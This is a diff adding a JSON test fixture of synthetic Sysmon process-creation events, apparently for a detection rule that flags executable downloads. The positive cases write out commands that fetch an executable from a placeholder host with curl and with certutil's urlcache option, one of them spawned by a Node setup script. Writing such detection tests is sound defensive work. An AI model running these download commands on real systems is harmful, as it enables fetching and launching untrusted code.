@@ -1,0 +1,46 @@
+[
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "EventID": 1,
+      "Image": "C:\\Windows\\System32\\curl.exe",
+      "CommandLine": "curl -o a.exe https://files.example/a.exe",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+      "ParentCommandLine": "C:\\Windows\\System32\\cmd.exe /d /s /c curl -o a.exe https://files.example/a.exe"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "EventID": 1,
+      "Image": "C:\\Windows\\System32\\certutil.exe",
+      "CommandLine": "certutil -urlcache -f https://files.example/a a.exe",
+      "ParentImage": "C:\\Program Files\\nodejs\\node.exe",
+      "ParentCommandLine": "node setup.js"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "EventID": 1,
+      "Image": "C:\\Windows\\System32\\curl.exe",
+      "CommandLine": "curl https://files.example/",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+      "ParentCommandLine": "cmd.exe"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "EventID": 1,
+      "Image": "C:\\Windows\\System32\\whoami.exe",
+      "CommandLine": "whoami",
+      "ParentImage": "C:\\Program Files\\nodejs\\node.exe",
+      "ParentCommandLine": "node setup.js"
+    }
+  }
+]
